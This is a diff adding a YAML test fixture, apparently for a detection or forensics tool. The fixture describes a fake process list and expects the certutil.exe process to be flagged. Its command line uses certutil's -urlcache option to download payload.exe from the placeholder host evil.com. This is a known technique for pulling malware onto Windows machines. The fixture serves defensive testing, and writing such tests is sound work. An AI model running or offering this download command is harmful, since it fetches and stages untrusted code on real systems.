@@ -1,0 +1,8 @@
+description: certutil.exe with -urlcache (LOLBin download)
+artifacts:
+  process:
+    - {pid: 4,    ppid: 0, name: System,       create_time: "2026-01-01T00:00:00Z", eprocess_addr: 4096}
+    - {pid: 1234, ppid: 4, name: certutil.exe, create_time: "2026-01-01T12:00:00Z", eprocess_addr: 8192,
+       cmdline: "certutil.exe -urlcache -split -f http://evil.com/payload.exe C:\\Temp\\payload.exe"}
+expect:
+  pids: [1234]
